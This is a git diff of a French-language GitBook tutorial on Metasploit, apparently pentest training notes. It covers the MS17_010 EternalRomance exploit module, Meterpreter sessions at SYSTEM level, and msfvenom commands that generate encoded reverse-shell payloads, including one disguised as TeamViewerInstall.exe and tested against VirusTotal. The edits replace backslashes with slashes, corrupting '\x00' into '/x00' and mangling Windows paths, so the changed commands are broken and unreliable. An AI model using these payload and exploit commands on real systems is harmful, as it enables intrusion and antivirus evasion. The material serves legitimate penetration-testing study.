@@ -1,4 +1,4 @@
----
+﻿---
 icon: rocket
 layout:
   width: default
@@ -138,9 +138,9 @@ search type:exploit platform:windows cve:2021 rank:excellent microsoft
 
 ### Utilisation des modules:
 
-Pour sélectionner notre premier module, nous devons d'abord en trouver un. Supposons que nous ayons une cible exécutant une version de SMB vulnérable aux exploits EternalRomance (MS17\_010). Nous avons constaté que le port 445 du serveur SMB est ouvert lors de l'analyse de la cible.
+Pour sélectionner notre premier module, nous devons d'abord en trouver un. Supposons que nous ayons une cible exécutant une version de SMB vulnérable aux exploits EternalRomance (MS17/_010). Nous avons constaté que le port 445 du serveur SMB est ouvert lors de l'analyse de la cible.
 
-**Recherche de MS17\_010**
+**Recherche de MS17/_010**
 
 `search ms17_010`
 
@@ -334,7 +334,7 @@ msf6 exploit(windows/smb/ms17_010_psexec) > run
 
 meterpreter> shell
 
-C:\Windows\system32>
+C:/Windows/system32>
 ```
 
 ## Targets
@@ -489,7 +489,7 @@ Au cours des 15 années d'existence du framework Metasploit, `Encoders`nous avon
 
 {% code overflow="wrap" %}
 ```sh
-msfvenom -p windows/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b '\x00' -f perl -e x86/shikata_ga_nai
+msfvenom -p windows/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b '/x00' -f perl -e x86/shikata_ga_nai
 ```
 {% endcode %}
 
@@ -499,7 +499,7 @@ msfvenom -p windows/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b '\x00' -f pe
 
 {% code overflow="wrap" %}
 ```bash
-msfvenom -a x86 --platform windows -p windows/shell/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b "\x00" -f perl
+msfvenom -a x86 --platform windows -p windows/shell/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b "/x00" -f perl
 ```
 {% endcode %}
 
@@ -510,7 +510,7 @@ Nous devrions maintenant regarder la première ligne du `$buf`et voir comment el
 ### **Generating Payload - With Encoding:**
 
 ```bash
-msfvenom -a x86 --platform windows -p windows/shell/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b "\x00" -f perl -e x86/shikata_ga_nai
+msfvenom -a x86 --platform windows -p windows/shell/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b "/x00" -f perl -e x86/shikata_ga_nai
 ```
 
 <figure><img src="../../.gitbook/assets/{6963439A-3BE4-4CA9-AFBF-9F1D68EF5AE4}.png" alt=""><figcaption></figcaption></figure>
@@ -527,7 +527,7 @@ msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_tcp LHOST=10.1
 
 <figure><img src="../../.gitbook/assets/{9D2F800E-06E5-46F0-B550-1CAB0EE070BB}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Cela va générer une charge utile au `exe`format TeamViewerInstall.exe, qui est censée fonctionner sur les processeurs d'architecture x86 pour la plate-forme Windows, avec une charge utile de shell reverse\_tcp Meterpreter cachée, codée une fois avec le schéma Shikata Ga Nai. Prenons le résultat et chargeons-le sur VirusTotal.
+Cela va générer une charge utile au `exe`format TeamViewerInstall.exe, qui est censée fonctionner sur les processeurs d'architecture x86 pour la plate-forme Windows, avec une charge utile de shell reverse/_tcp Meterpreter cachée, codée une fois avec le schéma Shikata Ga Nai. Prenons le résultat et chargeons-le sur VirusTotal.
 
 <figure><img src="../../.gitbook/assets/image (1075).png" alt=""><figcaption></figcaption></figure>
 
@@ -874,7 +874,7 @@ Active sessions
 
   Id  Name  Type                     Information                 Connection
   --  ----  ----                     -----------                 ----------
-  1         meterpreter x86/windows  NT AUTHORITY\SYSTEM @ MS01  10.10.10.129:443 -> 10.10.10.205:50501 (10.10.10.205)
+  1         meterpreter x86/windows  NT AUTHORITY/SYSTEM @ MS01  10.10.10.129:443 -> 10.10.10.205:50501 (10.10.10.205)
 ```
 
 **Interacting with a Session**
